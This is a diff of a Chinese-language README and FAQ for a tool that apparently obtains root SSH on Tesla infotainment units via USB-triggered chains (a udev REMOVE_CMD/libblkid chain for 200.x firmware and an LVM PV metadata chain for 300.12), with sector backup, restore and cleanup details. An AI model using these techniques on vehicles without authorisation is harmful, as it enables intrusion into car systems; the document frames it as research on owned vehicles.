+**200.x 的 `REMOVE_CMD` 链**：不能保证保留文件。程序只写末尾 N-2 那一个 512 字节扇区，但普通 U 盘的分区/文件系统可能覆盖到该位置，写入可能破坏文件内容或分区元数据（GPT 盘的 N-2 往往正落在备份 GPT 分区表区域，新写入和恢复均直接拒绝覆盖 GPT 元数据）。所以界面会要求明确确认只使用专用空盘（macOS 在确认前先用无提权预检阻止 GPT 等禁止布局，但预检不替代实际写入校验）；CLI 在无法证明目标扇区空闲时默认拒绝（mac 需 `--force-dedicated` 明确确认）。写入前会按带强制可靠介质标识（合法 UUID/序列号，拒绝占位与重复）、容量/块长/位置/布局/写后/载荷与严格时间的 v6（TRSBAK6，含 identity_key/header_sha256）格式保存唯一原始备份，原子发布并完整回读校验通过才改盘；同盘已有原始备份默认拒绝，显式确认覆盖（绑定当时候选/状态）时新备份保存的是本次操作前的盘面状态，旧备份归档为 `.old` 且不参与自动恢复（若前次尚未恢复，之后自动恢复只会回到上次制作后的盘面）；旧版（v2/v3/v4/v5 或裸 `.bak`）不参与候选/已有备份计数，发现时列出路径并提示用原盘重新制作，不自动删除或改写。「恢复 U 盘原扇区」只接受强身份且与当前盘介质标识/几何/布局/摘要完全匹配的唯一原始备份（拒绝旧版 v2/v3/v4/v5 及裸 `.bak`、残缺、GPT 元数据布局、弱身份或身份不符的备份；同盘不可读/损坏候选、找不到或 0/多份匹配时都提示「无法自动确定备份，请人工核对」，不按时间/随机数/内容猜测），恢复前核对写前布局与盘面摘要，只替换目标区，已是原文直接返回不写，写入/验证/回退状态分开报告（安全回退在外部改动或布局变化时禁止整块回写并报告未执行；确定未写或回退成功会还原原活动备份，状态未知保留新备份与归档旧备份并提示人工核对及路径），整块回读一致才显示成功。
+**300.12 的 LVM 链会清空 U 盘** —— 整盘写 128 MiB 镜像（读不出文件系统，需要重新格式化才能当普通 U 盘用）；所以它是单独一个按钮、写前弹确认，请用专用盘。
+
+**Q：300.12 车机该点哪个按钮？**
+①页 2b 区「制作 300.12 LVM 触发盘（整盘写）」。200.11 及以下还是「一键制作 U 盘并启动 SSH」。不确定固件版本就两个都试（互不干扰：LVM 盘整盘写，REMOVE_CMD 盘只动末扇区）。
 
 **Q：②页的配置读出来是空的？**
 隧道未连通时回落到内置 `catalog.tsv`（320 项，只有默认值没有当前值）。连通后走 `car_config.py --dump` 读车机真实值。
@@ -311,7 +373,7 @@ open app/RootSSH.app
 本项目仅供**你自己拥有或获授权**车辆的安全研究与自用调试。
 
 - 物理前提：能接触到车机 USB 口
-- 适用前提：车机固件支持 udev `REMOVE_CMD` 触发链，且其 `libblkid` 会把 U 盘上的 `E:xxx` 导出成环境变量（不同固件版本需实测）
+- 适用前提：200.x 及以下固件支持 udev `REMOVE_CMD` 触发链（且 `libblkid` 会把 `E:xxx` 导出成环境变量）；2026.26.300.12 走 LVM PV 元数据触发链（`lvm_usb.py` / 2b 区按钮）；两条链都需实测
 - 改动车机配置有风险，可能导致功能异常或 OTA 失败。**请先记下原始值，改完确认再离开**；程序在写入前会自动备份
 - 研究结束请清理：车机上的 `/home/tesla/fixip.sh`、`revwatch.sh`、`.ssh/sshd_tesla.conf` 及开机自启；电脑上点「停止后台服务」或 `./run.sh stop`
 
